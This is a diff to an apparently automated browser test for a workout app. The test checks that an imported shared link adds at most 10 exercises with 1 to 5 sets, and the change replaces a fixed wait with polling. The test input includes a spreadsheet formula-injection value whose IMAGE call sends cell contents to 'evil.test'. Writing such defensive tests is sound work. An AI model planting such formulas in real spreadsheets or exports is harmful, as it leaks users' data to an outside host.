@@ -7,7 +7,9 @@ const logA = h => h.writes.flatMap(w => (JSON.parse(w).data || [])).filter(d => 
 (async () => {
   const w = { n: 'Push', ex: [['Cable fly', 5000, '-1+IMAGE("https://evil.test/?"&A1)', '-2+HYPERLINK("x")'], ['-1+X', -4, '10', '2'], ...Array.from({ length: 12 }, (_, k) => ['Ex ' + k, 3, '8-12', '1-2'])] };
   let h = await open({ hash: '#steal=' + b64u(w), token: true, now: '2026-12-14T09:00:00' }); await h.page.waitForTimeout(1200);
-  await h.page.evaluate(() => document.querySelector('[data-act=stealadd]').click()); await h.page.waitForTimeout(3500);
+  await h.page.evaluate(() => document.querySelector('[data-act=stealadd]').click());
+  for (let t = 0; t < 15000 && logA(h).length < 10; t += 250) await h.page.waitForTimeout(250);   // a slow machine needs more than a fixed 3.5 s for 10 writes
+  await h.page.waitForTimeout(1500);   // then time for an 11th write, which must not come
   const a = logA(h);
   check('#345 a link adds at most 10 exercises', a.length === 10, a.length);
   check('#345 sets stay 1 to 5', a.every(v => v[3] >= 1 && v[3] <= 5), a.map(v => v[3]));
